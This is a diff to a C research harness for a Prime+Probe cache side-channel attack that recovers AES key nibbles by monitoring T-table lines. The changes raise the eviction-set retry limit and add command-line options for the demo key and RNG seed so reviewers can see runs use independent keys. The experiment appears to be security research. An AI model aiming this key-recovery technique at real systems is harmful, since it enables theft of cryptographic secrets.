@@ -92,7 +92,12 @@ static uint64_t *build_evset_array(uint64_t target_addr, int n, int thrDET, int 
 #if PREMAP_PAGES == 1
   ps_evset_premap(evict_mem);
 #endif
-  int attempt = 0, max_retry = 25;
+  // max_retry raised from 25 to 2000: a single ps_evset() attempt is cheap
+  // (sub-millisecond), but transient construction failures occur in bursts
+  // ("bad windows" of cache noise). With 256 sets built per full run, a
+  // per-set failure aborts the entire (possibly multi-minute) run, so we
+  // ride through bad windows with many more retries rather than giving up.
+  int attempt = 0, max_retry = 2000;
 retry:
   if (PS_SUCCESS != ps_evset(&evsetList, (char*)target_addr, n, evict_mem,
                               HUGE_PAGES_AVAILABLE, thrDET)) {
@@ -214,12 +219,26 @@ int main(int argc, char **argv) {
           g_prime_style == PRIME_SWEEP ? "sweep" :
           g_prime_style == PRIME_CACHEBLITZ ? "cacheblitz" : "primetime");
 
-  // Fixed demo key. The attacker does NOT get access to this value or to
-  // rk[]; it is only printed at the end for grading the recovered nibbles.
+  // Default demo key. Overridable via argv[4] (32 hex chars) so the harness
+  // can sweep many INDEPENDENT keys without recompiling (reviewer concern F:
+  // "report whether runs use independent keys"). The attacker process does
+  // NOT get access to this value or to rk[]; it is only printed at the end
+  // for grading the recovered nibbles.
   uint8_t secret_key[16] = {
     0x2b,0x7e,0x15,0x16,0x28,0xae,0xd2,0xa6,
     0xab,0xf7,0x15,0x88,0x09,0xcf,0x4f,0x3c
   };
+  if (argc > 4 && argv[4] && strlen(argv[4]) == 32) {
+    for (int b = 0; b < 16; b++) {
+      unsigned v; sscanf(argv[4] + 2*b, "%2x", &v); secret_key[b] = (uint8_t)v;
+    }
+  }
+  // Optional explicit RNG seed (argv[5]) for reproducible, independent runs;
+  // otherwise seed from wall-clock time as before. The seed controls the
+  // plaintext stream only; eviction sets are rebuilt fresh regardless, so
+  // each run still has an independently constructed eviction set.
+  unsigned rng_seed = (argc > 5 && argv[5]) ? (unsigned)strtoul(argv[5], NULL, 10)
+                                            : (unsigned)time(NULL);
 
   // Shared control block for attacker<->victim synchronization.
   victim_ctrl_t *ctrl = mmap(NULL, sizeof(*ctrl), PROT_READ|PROT_WRITE,
@@ -299,7 +318,8 @@ int main(int argc, char **argv) {
   if (!out) { perror(out_path); return 1; }
   fprintf(out, "key_byte,table,nibble,plaintext_byte,hit\n");
 
-  srand((unsigned)time(NULL));
+  srand(rng_seed);
+  fprintf(stderr, "RNG seed: %u\n", rng_seed);
 
   // For each key byte, monitor all 16 candidate lines of Te_{i%4}.
   // Each Te_j line M covers table entries [16*M, 16*M+16), i.e. all s_i
